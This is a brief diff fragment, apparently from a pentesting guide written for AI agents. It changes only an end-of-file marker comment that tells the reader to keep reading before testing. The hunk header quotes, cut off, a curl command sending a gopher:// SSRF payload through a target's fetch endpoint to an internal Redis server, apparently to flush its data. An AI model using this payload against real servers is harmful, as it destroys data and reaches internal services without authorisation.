@@ -316,4 +316,4 @@ curl "https://$TARGET/fetch?url=gopher://127.0.0.1:6379/_*1%0d%0a%248%0d%0aflush
 
 ---
 
-<!-- END-OF-SKILL v1.0 — If you cannot see this marker, you did NOT read the full file. Continue reading (offset/limit) until you reach it before any testing. -->
+<!-- END-OF-SKILL — If you cannot see this marker, you did NOT read the full file. Continue reading (offset/limit) until you reach it before any testing. -->
